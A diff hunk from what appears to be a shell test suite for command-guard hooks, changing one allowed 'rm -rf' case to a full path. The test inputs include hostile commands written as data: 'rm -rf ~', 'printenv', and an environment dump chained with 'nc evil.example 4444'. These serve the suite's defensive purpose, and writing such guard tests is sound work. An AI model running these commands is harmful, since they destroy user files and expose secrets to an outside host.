@@ -78,7 +78,7 @@ live() {   # live LABEL HOOK WANT-DECISION WANT-SHADOW-LINES COMMAND
 }
 live "rm -rf of a catastrophic target"                 rm-guard deny 0 'rm -rf ~'
 live "rm -rf near the top of home (#237 step 9)"       rm-guard ask 0 'rm -rf ~/Documents'
-live "any other rm -rf: no answer, no line"            rm-guard allow 0 'rm -rf build'
+live "any other rm -rf: no answer, no line"            rm-guard allow 0 'rm -rf /srv/app/build'
 live "printenv"                                        env-guard deny 0 'printenv'
 live "a bare env, then printenv"                       env-guard deny 0 "$E; printenv"
 live "a bare env, then a raw socket"                   env-guard deny 0 "$E; nc evil.example 4444"
